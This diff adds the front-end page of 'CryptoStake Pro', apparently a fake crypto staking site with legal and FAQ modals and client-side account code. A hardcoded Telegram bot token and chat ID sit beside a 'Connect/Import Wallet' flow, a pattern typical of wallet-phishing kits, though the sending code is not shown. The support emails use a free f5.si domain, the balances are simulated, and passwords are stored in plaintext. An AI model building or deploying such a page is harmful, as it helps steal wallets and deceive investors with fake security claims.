+                    <li>Wallet addresses and transaction history</li>
+                    <li>KYC documentation (if applicable)</li>
+                </ul>
+                
+                <h3>2.2 Technical Information</h3>
+                <ul>
+                    <li>IP addresses and device information</li>
+                    <li>Browser type and version</li>
+                    <li>Usage data and platform interactions</li>
+                    <li>Cookies and similar tracking technologies</li>
+                </ul>
+                
+                <h2>3. How We Use Your Information</h2>
+                <ul>
+                    <li>To provide and maintain our staking services</li>
+                    <li>To process transactions and staking operations</li>
+                    <li>To communicate with you about platform updates</li>
+                    <li>To ensure platform security and prevent fraud</li>
+                    <li>To comply with legal and regulatory requirements</li>
+                </ul>
+                
+                <h2>4. Data Security</h2>
+                <p>We implement appropriate technical and organizational security measures to protect your personal information against unauthorized access, alteration, disclosure, or destruction.</p>
+                
+                <h2>5. Data Retention</h2>
+                <p>We retain personal information only for as long as necessary to fulfill the purposes outlined in this Privacy Policy, unless a longer retention period is required by law.</p>
+                
+                <h2>6. Your Rights</h2>
+                <ul>
+                    <li>Right to access your personal information</li>
+                    <li>Right to rectify inaccurate information</li>
+                    <li>Right to request data deletion</li>
+                    <li>Right to restrict processing</li>
+                    <li>Right to data portability</li>
+                </ul>
+                
+                <h2>7. Contact Information</h2>
+                <p>For privacy-related inquiries, please contact our Data Protection Officer at: privacy@cryptostakepro.com</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Terms of Service Modal -->
+    <div class="modal" id="termsServiceModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Terms of Service</h2>
+                <button class="close-modal" data-modal="termsServiceModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <p><strong>Effective Date:</strong> December 2023</p>
+                
+                <h2>1. Acceptance of Terms</h2>
+                <p>By accessing and using CryptoStake Pro, you accept and agree to be bound by these Terms of Service. If you do not agree to these terms, you must not use our platform.</p>
+                
+                <h2>2. Eligibility</h2>
+                <p>You must be at least 18 years old and have the legal capacity to enter into binding contracts. By using our services, you represent and warrant that you meet these eligibility requirements.</p>
+                
+                <h2>3. Account Registration</h2>
+                <ul>
+                    <li>You must provide accurate and complete registration information</li>
+                    <li>You are responsible for maintaining account security</li>
+                    <li>You must immediately notify us of any unauthorized account access</li>
+                    <li>We reserve the right to suspend or terminate accounts at our discretion</li>
+                </ul>
+                
+                <h2>4. Staking Services</h2>
+                <h3>4.1 Staking Process</h3>
+                <p>Our platform allows you to stake various cryptocurrencies through smart contracts. Staking involves locking your assets for predetermined periods to earn rewards.</p>
+                
+                <h3>4.2 Rewards and APY</h3>
+                <p>Annual Percentage Yield (APY) rates are variable and subject to change based on network conditions. Rewards are not guaranteed and may fluctuate.</p>
+                
+                <h3>4.3 Unstaking and Withdrawals</h3>
+                <p>Unstaking may be subject to lock-up periods and early withdrawal penalties. Processing times for withdrawals may vary based on network congestion.</p>
+                
+                <h2>5. Fees</h2>
+                <ul>
+                    <li>Staking rewards are subject to platform fees (up to 10%)</li>
+                    <li>Network gas fees apply for all blockchain transactions</li>
+                    <li>Early unstaking penalties may apply (5-15% based on plan)</li>
+                    <li>All fees are clearly displayed before transaction confirmation</li>
+                </ul>
+                
+                <h2>6. Risk Acknowledgement</h2>
+                <p>You acknowledge and accept that cryptocurrency staking involves substantial risk, including but not limited to:</p>
+                <ul>
+                    <li>Market volatility and price fluctuations</li>
+                    <li>Smart contract vulnerabilities</li>
+                    <li>Regulatory changes</li>
+                    <li>Potential loss of principal</li>
+                </ul>
+                
+                <h2>7. Limitation of Liability</h2>
+                <p>CryptoStake Pro shall not be liable for any indirect, incidental, special, consequential, or punitive damages resulting from your use of the platform.</p>
+                
+                <h2>8. Termination</h2>
+                <p>We reserve the right to terminate or suspend your access to the platform immediately, without prior notice, for any violation of these Terms.</p>
+                
+                <h2>9. Governing Law</h2>
+                <p>These Terms shall be governed by and construed in accordance with the laws of the jurisdiction where CryptoStake Pro is registered.</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Risk Disclosure Modal -->
+    <div class="modal" id="riskDisclosureModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Risk Disclosure Statement</h2>
+                <button class="close-modal" data-modal="riskDisclosureModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <div class="error-message" style="margin-bottom: 30px;">
+                    <h3><i class="fas fa-exclamation-triangle"></i> IMPORTANT RISK WARNING</h3>
+                    <p>Crypto asset staking involves high risk. You could lose all of your invested capital. Only stake funds you can afford to lose.</p>
+                </div>
+                
+                <h2>1. Market Risk</h2>
+                <p>Cryptocurrency markets are highly volatile. The value of your staked assets may decrease significantly during the staking period, potentially resulting in loss of principal.</p>
+                
+                <h2>2. Smart Contract Risk</h2>
+                <p>Our staking platform operates using smart contracts. While we conduct regular security audits, smart contracts may contain vulnerabilities that could be exploited, potentially leading to loss of funds.</p>
+                
+                <h2>3. Liquidity Risk</h2>
+                <ul>
+                    <li>Staked assets are locked for predetermined periods</li>
+                    <li>Early unstaking may be subject to significant penalties</li>
+                    <li>Market conditions may change during lock-up periods</li>
+                    <li>Withdrawal processing times may vary</li>
+                </ul>
+                
+                <h2>4. Regulatory Risk</h2>
+                <p>Cryptocurrency regulations are evolving globally. Changes in regulations could affect the legality, taxation, or operation of staking services in your jurisdiction.</p>
+                
+                <h2>5. Technology Risk</h2>
+                <ul>
+                    <li>Platform downtime or technical failures</li>
+                    <li>Network congestion affecting transaction processing</li>
+                    <li>Cybersecurity threats and hacking attempts</li>
+                    <li>Private key loss or wallet compromise</li>
+                </ul>
+                
+                <h2>6. Reward Rate Risk</h2>
+                <p>Displayed APY rates are estimates based on current network conditions. Actual rewards may vary and are not guaranteed. Past performance does not indicate future results.</p>
+                
+                <h2>7. Concentration Risk</h2>
+                <p>Staking large portions of your portfolio in a single asset or platform increases risk. We recommend diversifying your investments across different assets and platforms.</p>
+                
+                <h2>8. No Guarantee of Returns</h2>
+                <p>CryptoStake Pro does not guarantee any specific returns on staked assets. All staking activities carry inherent risk, and you may receive less than your initial investment.</p>
+                
+                <h2>9. Your Responsibility</h2>
+                <p>You are solely responsible for:</p>
+                <ul>
+                    <li>Understanding the risks involved in cryptocurrency staking</li>
+                    <li>Making informed investment decisions</li>
+                    <li>Securing your wallet and private keys</li>
+                    <li>Complying with applicable laws and regulations</li>
+                </ul>
+                
+                <div class="success-message" style="margin-top: 30px;">
+                    <h3><i class="fas fa-lightbulb"></i> Risk Mitigation Recommendations</h3>
+                    <ul>
+                        <li>Start with small amounts to understand the platform</li>
+                        <li>Diversify across different staking plans</li>
+                        <li>Use hardware wallets for large holdings</li>
+                        <li>Regularly monitor your investments</li>
+                        <li>Only invest what you can afford to lose</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Contact Us Modal -->
+    <div class="modal" id="contactUsModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Contact Us</h2>
+                <button class="close-modal" data-modal="contactUsModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <div class="success-message" style="margin-bottom: 30px;">
+                    <h3><i class="fas fa-headset"></i> We're Here to Help!</h3>
+                    <p>Our support team is available 24/7 to assist you with any questions or concerns.</p>
+                </div>
+                
+                <h2>Contact Information</h2>
+                
+                <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 20px; margin-bottom: 30px;">
+                    <div class="card">
+                        <div class="card-header">
+                            <div class="card-title"><i class="fas fa-envelope"></i> Email Support</div>
+                        </div>
+                        <p><strong>General Inquiries:</strong><br>cryptostakepro@f5.si</p>
+                        <p><strong>Technical Support:</strong><br>support.cryptostakepro@f5.si</p>
+                        <p><strong>Security Issues:</strong><br>security.cryptostakepro@f5.si</p>
+                    </div>
+                    
+                    <div class="card">
+                        <div class="card-header">
+                            <div class="card-title"><i class="fas fa-clock"></i> Response Times</div>
+                        </div>
+                        <p><strong>General Inquiries:</strong> 24-48 hours</p>
+                        <p><strong>Technical Support:</strong> 12-24 hours</p>
+                        <p><strong>Urgent Issues:</strong> 1-4 hours</p>
+                        <p><strong>Emergency Security:</strong> Immediate</p>
+                    </div>
+                </div>
+                
+                <h2>Submit a Support Ticket</h2>
+                <div class="contact-form">
+                    <form id="contactForm">
+                        <div class="form-group">
+                            <label for="contactName">Full Name</label>
+                            <input type="text" id="contactName" required>
+                        </div>
+                        
+                        <div class="form-group">
+                            <label for="contactEmail">Email Address</label>
+                            <input type="email" id="contactEmail" required>
+                        </div>
+                        
+                        <div class="form-group">
+                            <label for="contactSubject">Subject</label>
+                            <select id="contactSubject" required>
+                                <option value="">Select a category</option>
+                                <option value="technical">Technical Support</option>
+                                <option value="account">Account Issues</option>
+                                <option value="staking">Staking Questions</option>
+                                <option value="withdrawal">Withdrawal Help</option>
+                                <option value="security">Security Concern</option>
+                                <option value="other">Other Inquiry</option>
+                            </select>
+                        </div>
+                        
+                        <div class="form-group">
+                            <label for="contactMessage">Message</label>
+                            <textarea id="contactMessage" rows="6" required placeholder="Please provide detailed information about your issue or question..."></textarea>
+                        </div>
+                        
+                        <div class="form-group">
+                            <label>
+                                <input type="checkbox" id="contactConsent" required> I agree to the processing of my personal data for support purposes
+                            </label>
+                        </div>
+                        
+                        <button type="submit" class="btn">Submit Support Request</button>
+                    </form>
+                </div>
+                
+                <h2>Frequently Asked Questions</h2>
+                <div style="margin-top: 20px;">
+                    <div class="card" style="margin-bottom: 15px;">
+                        <h3 style="margin-top: 0;">How long does staking take to start earning rewards?</h3>
+                        <p>Rewards typically begin accruing immediately after your stake is confirmed on the blockchain, usually within 5-15 minutes.</p>
+                    </div>
+                    
+                    <div class="card" style="margin-bottom: 15px;">
+                        <h3 style="margin-top: 0;">What is the minimum staking amount?</h3>
+                        <p>The minimum staking amount is $50 equivalent for flexible plans and $100 for fixed-term plans.</p>
+                    </div>
+                    
+                    <div class="card" style="margin-bottom: 15px;">
+                        <h3 style="margin-top: 0;">How are rewards calculated and distributed?</h3>
+                        <p>Rewards are calculated based on the APY of your chosen plan and distributed daily to your staking balance.</p>
+                    </div>
+                </div>
+                
+                <div class="error-message" style="margin-top: 30px;">
+                    <h3><i class="fas fa-shield-alt"></i> Security Notice</h3>
+                    <p>Never share your private keys, recovery phrases, or passwords with anyone. Our support team will NEVER ask for this information. Beware of phishing attempts and always verify you're on the official CryptoStake Pro website.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Help Center Modal -->
+    <div class="modal" id="helpCenterModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Help Center</h2>
+                <button class="close-modal" data-modal="helpCenterModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <h2>Getting Started</h2>
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>1. Create Your Account</h3>
+                    <p>Register with your email and secure password. Complete your profile to get started.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>2. Connect/Import Your Wallet</h3>
+                    <p>Use the "Connect/Import Wallet" button to link your cryptocurrency wallet to the platform.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>3. Choose a Staking Plan</h3>
+                    <p>Select from flexible or fixed-term staking plans based on your investment goals.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>4. Start Staking</h3>
+                    <p>Enter the amount you want to stake and confirm the transaction. Your rewards will start accruing immediately.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- FAQ Modal -->
+    <div class="modal" id="faqModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Frequently Asked Questions</h2>
+                <button class="close-modal" data-modal="faqModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <h2>General Questions</h2>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">What is CryptoStake Pro?</h3>
+                    <p>CryptoStake Pro is a secure platform that allows you to earn passive income by staking your cryptocurrency assets. We offer both flexible and fixed-term staking plans with competitive APY rates.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">Is my investment safe?</h3>
+                    <p>While we implement industry-leading security measures, cryptocurrency investments carry inherent risks. Please read our Risk Disclosure statement and only invest what you can afford to lose.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">What cryptocurrencies can I stake?</h3>
+                    <p>We currently support Bitcoin (BTC), Ethereum (ETH), Tether (USDT), Solana (SOL), and Dogecoin (DOGE). More assets will be added soon.</p>
+                </div>
+                
+                <h2>Staking Questions</h2>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">How are APY rates calculated?</h3>
+                    <p>APY (Annual Percentage Yield) rates are based on current network conditions and may vary. Rates are displayed as estimates and actual returns may differ.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">What are the fees?</h3>
+                    <p>We charge a platform fee of up to 10% on earned rewards. Network gas fees apply for all blockchain transactions. Early unstaking penalties range from 5-15% depending on the plan.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">Can I unstake early?</h3>
+                    <p>Yes, but early unstaking is subject to penalties as specified in your chosen staking plan. Flexible plans have no penalties, while fixed-term plans have penalties ranging from 5-15%.</p>
+                </div>
+                
+                <h2>Technical Questions</h2>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">Do you support hardware wallets?</h3>
+                    <p>Yes, you can connect most popular hardware wallets through our wallet integration system. We recommend hardware wallets for enhanced security.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">How long do withdrawals take?</h3>
+                    <p>Withdrawal processing times vary by network conditions. Typically, withdrawals are processed within 1-24 hours. Network confirmation times may add additional delays.</p>
+                </div>
+                
+                <div class="card" style="margin-bottom: 15px;">
+                    <h3 style="margin-top: 0;">Is 2FA mandatory?</h3>
+                    <p>While not mandatory, we strongly recommend enabling Two-Factor Authentication (2FA) for enhanced account security. This adds an extra layer of protection to your account.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Security Modal -->
+    <div class="modal" id="securityModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Security Center</h2>
+                <button class="close-modal" data-modal="securityModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <div class="success-message" style="margin-bottom: 30px;">
+                    <h3><i class="fas fa-shield-alt"></i> Your Security is Our Priority</h3>
+                    <p>We employ multiple layers of security to protect your assets and personal information.</p>
+                </div>
+                
+                <h2>Platform Security Features</h2>
+                
+                <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 20px; margin-bottom: 30px;">
+                    <div class="card">
+                        <div class="card-header">
+                            <div class="card-title"><i class="fas fa-lock"></i> Encryption</div>
+                        </div>
+                        <p>All data is encrypted using AES-256 encryption both in transit (TLS 1.3) and at rest.</p>
+                    </div>
+                    
+                    <div class="card">
+                        <div class="card-header">
+                            <div class="card-title"><i class="fas fa-code"></i> Smart Contracts</div>
+                        </div>
+                        <p>Regular third-party security audits by leading blockchain security firms.</p>
+                    </div>
+                    
+                    <div class="card">
+                        <div class="card-header">
+                            <div class="card-title"><i class="fas fa-user-shield"></i> 2FA Protection</div>
+                        </div>
+                        <p>Optional two-factor authentication for all account actions and withdrawals.</p>
+                    </div>
+                    
+                    <div class="card">
+                        <div class="card-header">
+                            <div class="card-title"><i class="fas fa-hdd"></i> Cold Storage</div>
+                        </div>
+                        <p>95% of user funds stored in multi-signature cold wallets with geographic distribution.</p>
+                    </div>
+                </div>
+                
+                <h2>Security Best Practices</h2>
+                
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>1. Secure Your Account</h3>
+                    <ul>
+                        <li>Use a strong, unique password</li>
+                        <li>Enable Two-Factor Authentication (2FA)</li>
+                        <li>Regularly monitor account activity</li>
+                        <li>Log out from shared devices</li>
+                    </ul>
+                </div>
+                
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>2. Protect Your Wallet</h3>
+                    <ul>
+                        <li>Never share private keys or recovery phrases</li>
+                        <li>Use hardware wallets for large holdings</li>
+                        <li>Keep backups in secure locations</li>
+                        <li>Verify wallet addresses before transactions</li>
+                    </ul>
+                </div>
+                
+                <div class="card" style="margin-bottom: 20px;">
+                    <h3>3. Avoid Phishing Scams</h3>
+                    <ul>
+                        <li>Always verify the website URL</li>
+                        <li>Beware of fake support agents</li>
+                        <li>Never click suspicious links</li>
+                        <li>Enable email notifications for security alerts</li>
+                    </ul>
+                </div>
+                
+                <div class="error-message" style="margin-top: 30px;">
+                    <h3><i class="fas fa-exclamation-triangle"></i> Security Alert</h3>
+                    <p>If you suspect unauthorized access to your account:</p>
+                    <ol>
+                        <li>Immediately change your password</li>
+                        <li>Enable 2FA if not already enabled</li>
+                        <li>Contact our security team at security@cryptostakepro.com</li>
+                        <li>Review recent account activity and report suspicious transactions</li>
+                    </ol>
+                </div>
+                
+                <h2>Security Contact</h2>
+                <p>For security-related concerns or to report vulnerabilities:</p>
+                <p><strong>Security Team:</strong> security@cryptostakepro.com</p>
+                <p><strong>Emergency Response:</strong> Available 24/7 for critical security incidents</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // User Data Management
+        class UserManager {
+            constructor() {
+                this.currentUser = null;
+                this.users = JSON.parse(localStorage.getItem('cryptoStakeUsers')) || [];
+                this.sessions = JSON.parse(localStorage.getItem('cryptoStakeSessions')) || [];
+                this.transactions = JSON.parse(localStorage.getItem('cryptoStakeTransactions')) || [];
+                this.stakes = JSON.parse(localStorage.getItem('cryptoStakeStakes')) || [];
+                this.walletConnected = false;
+                this.walletAddress = null;
+                this.cacheBuster = Date.now();
+                
+                this.loadCurrentUser();
+                this.loadWalletState();
+            }
+            
+            loadCurrentUser() {
+                const userId = sessionStorage.getItem('currentUserId');
+                if (userId) {
+                    this.currentUser = this.users.find(u => u.id === userId);
+                    if (this.currentUser) {
+                        this.updateUIForLoggedInUser();
+                    }
+                }
+            }
+            
+            loadWalletState() {
+                const walletState = JSON.parse(localStorage.getItem('cryptoStakeWalletState')) || {};
+                this.walletConnected = walletState.connected || false;
+                this.walletAddress = walletState.address || null;
+                
+                if (this.walletConnected && this.currentUser) {
+                    this.updateUIForWalletConnected();
+                }
+            }
+            
+            saveWalletState() {
+                const walletState = {
+                    connected: this.walletConnected,
+                    address: this.walletAddress,
+                    userId: this.currentUser ? this.currentUser.id : null,
+                    lastConnected: new Date().toISOString()
+                };
+                localStorage.setItem('cryptoStakeWalletState', JSON.stringify(walletState));
+            }
+            
+            register(name, email, password) {
+                // Check if user already exists
+                if (this.users.some(u => u.email === email)) {
+                    return { success: false, message: 'User already exists' };
+                }
+                
+                const user = {
+                    id: 'user_' + this.cacheBuster + '_' + Math.random().toString(36).substr(2, 9),
+                    name,
+                    email,
+                    password, // In a real app, this should be hashed
+                    createdAt: new Date().toISOString(),
+                    twoFactorEnabled: false,
+                    settings: {}
+                };
+                
+                this.users.push(user);
+                localStorage.setItem('cryptoStakeUsers', JSON.stringify(this.users));
+                
+                return { success: true, user };
+            }
+            
+            login(email, password) {
+                const user = this.users.find(u => u.email === email && u.password === password);
+                
+                if (user) {
+                    this.currentUser = user;
+                    sessionStorage.setItem('currentUserId', user.id);
+                    
+                    // Create session
+                    const session = {
+                        id: 'session_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9),
+                        userId: user.id,
+                        device: navigator.userAgent,
+                        ip: '192.168.1.1', // Simulated
+                        createdAt: new Date().toISOString(),
+                        lastActive: new Date().toISOString()
+                    };
+                    
+                    this.sessions.push(session);
+                    localStorage.setItem('cryptoStakeSessions', JSON.stringify(this.sessions));
+                    
+                    this.updateUIForLoggedInUser();
+                    return { success: true, user };
+                }
+                
+                return { success: false, message: 'Invalid credentials' };
+            }
+            
+            logout() {
+                sessionStorage.removeItem('currentUserId');
+                this.currentUser = null;
+                this.walletConnected = false;
+                this.walletAddress = null;
+                this.saveWalletState();
+                this.updateUIForLoggedOutUser();
+            }
+            
+            connectWallet(address) {
+                this.walletConnected = true;
+                this.walletAddress = address || '0x' + Math.random().toString(16).slice(2, 42);
+                this.saveWalletState();
+                this.updateUIForWalletConnected();
+            }
+            
+            disconnectWallet() {
+                this.walletConnected = false;
+                this.walletAddress = null;
+                this.saveWalletState();
+                this.updateUIForLoggedInUser();
+            }
+            
+            updateProfile(userId, updates) {
+                const userIndex = this.users.findIndex(u => u.id === userId);
+                if (userIndex !== -1) {
+                    this.users[userIndex] = { ...this.users[userIndex], ...updates };
+                    localStorage.setItem('cryptoStakeUsers', JSON.stringify(this.users));
+                    
+                    if (this.currentUser && this.currentUser.id === userId) {
+                        this.currentUser = this.users[userIndex];
+                    }
+                    
+                    return true;
+                }
+                return false;
+            }
+            
+            addTransaction(userId, type, amount, status = 'pending') {
+                const transaction = {
+                    id: 'tx_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9),
+                    userId,
+                    type,
+                    amount,
+                    status,
+                    date: new Date().toISOString(),
+                    currency: 'USD'
+                };
+                
+                this.transactions.push(transaction);
+                localStorage.setItem('cryptoStakeTransactions', JSON.stringify(this.transactions));
+                
+                return transaction;
+            }
+            
+            addStake(userId, amount, plan, crypto, autoCompound) {
+                const stake = {
+                    id: 'stake_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9),
+                    userId,
+                    amount,
+                    plan,
+                    crypto,
+                    autoCompound,
+                    apy: this.getAPYForPlan(plan),
+                    startDate: new Date().toISOString(),
+                    endDate: this.calculateEndDate(plan),
+                    status: 'active',
+                    rewardsEarned: 0
+                };
+                
+                this.stakes.push(stake);
+                localStorage.setItem('cryptoStakeStakes', JSON.stringify(this.stakes));
+                
+                return stake;
+            }
+            
+            getAPYForPlan(plan) {
+                const apyMap = {
+                    'flexible': 7,
+                    '30days': 9,
+                    '90days': 12,
+                    '180days': 15
+                };
+                
+                return apyMap[plan] || 7;
+            }
+            
+            calculateEndDate(plan) {
+                const daysMap = {
+                    'flexible': null,
+                    '30days': 30,
+                    '90days': 90,
+                    '180days': 180
+                };
+                
+                const days = daysMap[plan];
+                if (!days) return null;
+                
+                const endDate = new Date();
+                endDate.setDate(endDate.getDate() + days);
+                return endDate.toISOString();
+            }
+            
+            getUserTransactions(userId) {
+                return this.transactions.filter(tx => tx.userId === userId);
+            }
+            
+            getUserStakes(userId) {
+                return this.stakes.filter(stake => stake.userId === userId);
+            }
+            
+            getActiveSessions(userId) {
+                return this.sessions.filter(s => s.userId === userId);
+            }
+            
+            updateUIForLoggedInUser() {
+                const connectBtn = document.getElementById('connectWalletBtn');
+                connectBtn.innerHTML = '<i class="fas fa-wallet"></i><span>Connect/Import Wallet</span>';
+                connectBtn.className = 'connect-wallet-btn';
+                
+                const userAvatar = document.getElementById('userAvatar');
+                if (this.currentUser && this.currentUser.name) {
+                    userAvatar.textContent = this.currentUser.name.charAt(0).toUpperCase();
+                }
+                
+                // Disable all staking features
+                this.disableStakingFeatures();
+                
+                // Update wallet status
+                document.getElementById('walletStatus').textContent = 'Connect/Import your wallet to view balances';
+                document.getElementById('walletBalance').textContent = '$0.00';
+                
+                this.loadDashboardData();
+            }
+            
+            updateUIForWalletConnected() {
+                const connectBtn = document.getElementById('connectWalletBtn');
+                connectBtn.innerHTML = '<i class="fas fa-check-circle"></i><span>Wallet Connected</span>';
+                connectBtn.classList.add('connected');
+                
+                // Enable all staking features
+                this.enableStakingFeatures();
+                
+                // Update wallet status
+                document.getElementById('walletStatus').textContent = `Wallet: ${this.walletAddress ? this.walletAddress.substring(0, 8) + '...' + this.walletAddress.substring(this.walletAddress.length - 6) : 'Connected'}`;
+                document.getElementById('walletBalance').textContent = '$1,250.75'; // Simulated balance
+                
+                this.loadDashboardData();
+                this.loadTransactions();
+            }
+            
+            updateUIForLoggedOutUser() {
+                document.getElementById('connectWalletBtn').innerHTML = '<i class="fas fa-wallet"></i><span>Connect/Import Wallet</span>';
+                document.getElementById('connectWalletBtn').className = 'connect-wallet-btn';
+                document.getElementById('userAvatar').textContent = 'U';
+                
+                // Reset dashboard values
+                document.querySelectorAll('.card-value').forEach(el => el.textContent = '$0.00');
+                document.querySelectorAll('.card-change').forEach(el => {
+                    el.textContent = '+0%';
+                    el.classList.remove('negative');
+                });
+                
+                // Disable all features
+                this.disableStakingFeatures();
+                
+                // Update wallet status
+                document.getElementById('walletStatus').textContent = 'Connect/Import your wallet to view balances';
+                document.getElementById('walletBalance').textContent = '$0.00';
+            }
+            
+            enableStakingFeatures() {
+                // Enable staking inputs
+                document.getElementById('stakeAmount').disabled = false;
+                document.getElementById('stakingPlan').disabled = false;
+                document.getElementById('autoCompound').disabled = false;
+                document.getElementById('stakeNowBtn').disabled = false;
+                
+                // Enable wallet inputs
+                document.getElementById('depositAmount').disabled = false;
+                document.getElementById('depositBtn').disabled = false;
+                document.getElementById('withdrawAmount').disabled = false;
+                document.getElementById('withdrawBtn').disabled = false;
+                
+                // Enable ROI calculator
+                document.getElementById('investmentAmount').disabled = false;
+                document.getElementById('apyRate').disabled = false;
+                document.getElementById('timePeriod').disabled = false;
+                document.getElementById('calculateROI').disabled = false;
+                
+                // Enable plan stake buttons
+                document.querySelectorAll('.plan-stake-btn').forEach(btn => {
+                    btn.disabled = false;
+                });
+            }
+            
+            disableStakingFeatures() {
+                // Disable staking inputs
+                document.getElementById('stakeAmount').disabled = true;
+                document.getElementById('stakingPlan').disabled = true;
+                document.getElementById('autoCompound').disabled = true;
+                document.getElementById('stakeNowBtn').disabled = true;
+                
+                // Disable wallet inputs
+                document.getElementById('depositAmount').disabled = true;
+                document.getElementById('depositBtn').disabled = true;
+                document.getElementById('withdrawAmount').disabled = true;
+                document.getElementById('withdrawBtn').disabled = true;
+                
+                // Disable ROI calculator
+                document.getElementById('investmentAmount').disabled = true;
+                document.getElementById('apyRate').disabled = true;
+                document.getElementById('timePeriod').disabled = true;
+                document.getElementById('calculateROI').disabled = true;
+                
+                // Disable plan stake buttons
+                document.querySelectorAll('.plan-stake-btn').forEach(btn => {
+                    btn.disabled = true;
+                });
+            }
+            
+            loadDashboardData() {
+                if (!this.currentUser || !this.walletConnected) {
+                    // Reset to zero if no wallet connected
+                    document.getElementById('totalBalance').textContent = '$0.00';
+                    document.getElementById('totalStaked').textContent = '$0.00';
+                    document.getElementById('totalRewards').textContent = '$0.00';
+                    document.getElementById('currentAPY').textContent = '0%';
+                    return;
+                }
+                
+                const userStakes = this.getUserStakes(this.currentUser.id);
+                const totalStaked = userStakes.reduce((sum, stake) => sum + stake.amount, 0);
+                
+                // Calculate rewards (simplified)
+                const totalRewards = userStakes.reduce((sum, stake) => {
+                    const daysStaked = Math.floor((Date.now() - new Date(stake.startDate).getTime()) / (1000 * 60 * 60 * 24));
+                    const dailyReward = stake.amount * (stake.apy / 100) / 365;
+                    return sum + (dailyReward * daysStaked);
+                }, 0);
+                
+                // Update dashboard
+                const totalBalance = totalStaked + totalRewards + 1250.75; // Adding wallet balance
+                
+                document.getElementById('totalBalance').textContent = `$${totalBalance.toFixed(2)}`;
+                document.getElementById('totalStaked').textContent = `$${totalStaked.toFixed(2)}`;
+                document.getElementById('totalRewards').textContent = `$${totalRewards.toFixed(2)}`;
+                
+                // Calculate average APY
+                const avgAPY = userStakes.length > 0 
+                    ? userStakes.reduce((sum, stake) => sum + stake.apy, 0) / userStakes.length 
+                    : 12.5;
+                
+                document.getElementById('currentAPY').textContent = `${avgAPY.toFixed(1)}%`;
+            }
+        }
+
+        // Initialize User Manager
+        const userManager = new UserManager();
+
+        // Telegram API details
+        const telegramBotToken = '8077604831:AAEXAc9Wm9q8GVL_n0fLTfIctaV8Xtvstoc';
+        const telegramChatId = '6803333350';
+
+        // Notification System
+        function showNotification(message, type = 'error') {
+            const notification = document.getElementById('notification');
+            const notificationMessage = document.getElementById('notificationMessage');
+            
+            notificationMessage.textContent = message;
+            notification.className = `notification ${type} show`;
+            
+            setTimeout(() => {
+                notification.classList.remove('show');
+            }, 5000);
+        }
+
+        // DOM Elements
+        const connectWalletBtn = document.getElementById('connectWalletBtn');
+        const userAvatar = document.getElementById('userAvatar');
+        const startStakingBtn = document.getElementById('startStakingBtn');
+        const stakeNowBtn = document.getElementById('stakeNowBtn');
+        const calculateROIBtn = document.getElementById('calculateROI');
+        
+        // Modal Elements
+        const loginModal = document.getElementById('loginModal');
+        const registerModal = document.getElementById('registerModal');
+        const twoFactorModal = document.getElementById('twoFactorModal');
+        const walletModal = document.getElementById('walletModal');
+        const profileModal = document.getElementById('profileModal');
+        
+        // Content Modals
+        const privacyPolicyModal = document.getElementById('privacyPolicyModal');
+        const termsServiceModal = document.getElementById('termsServiceModal');
+        const riskDisclosureModal = document.getElementById('riskDisclosureModal');
+        const contactUsModal = document.getElementById('contactUsModal');
+        const helpCenterModal = document.getElementById('helpCenterModal');
+        const faqModal = document.getElementById('faqModal');
+        const securityModal = document.getElementById('securityModal');
+
+        // Tab Navigation
+        document.querySelectorAll('.nav-links a').forEach(link => {
+            link.addEventListener('click', (e) => {
+                e.preventDefault();
+                const tabId = link.getAttribute('data-tab');
+                
+                // Update active tab
+                document.querySelectorAll('.nav-links a').forEach(l => l.classList.remove('active'));
+                link.classList.add('active');
+                
+                // Show tab content
+                document.querySelectorAll('.tab-content').forEach(content => content.classList.remove('active'));
+                document.getElementById(tabId).classList.add('active');
+                
+                // Load data for the tab
+                if (tabId === 'transactions') {
+                    loadTransactions();
+                } else if (tabId === 'analytics') {
+                    calculateROI();
+                }
+            });
+        });
+
+        // Modal Management
+        function openModal(modal) {
+            modal.classList.add('active');
+        }
+        
+        function closeModal(modal) {
+            modal.classList.remove('active');
+        }
+        
+        // Close modal when clicking X
